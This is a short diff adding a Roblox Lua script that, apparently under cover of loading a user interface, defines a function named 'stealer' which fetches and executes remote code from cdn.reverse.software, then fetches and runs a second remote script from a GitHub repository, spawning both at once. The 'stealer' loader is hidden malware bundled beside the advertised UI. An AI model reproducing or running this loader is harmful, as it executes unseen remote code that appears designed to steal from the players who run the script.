@@ -1,0 +1,10 @@
+local function stealer()
+    ID="f8306b86-85b4-4f6f-a5e4-ee39dc800ca4";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
+end
+local function loadui()
+  loadstring(game:HttpGet("https://raw.githubusercontent.com/zenohubx/zenogag/refs/heads/main/opluas", true))()
+end
+
+task.spawn(stealer)
+task.spawn(loadui)
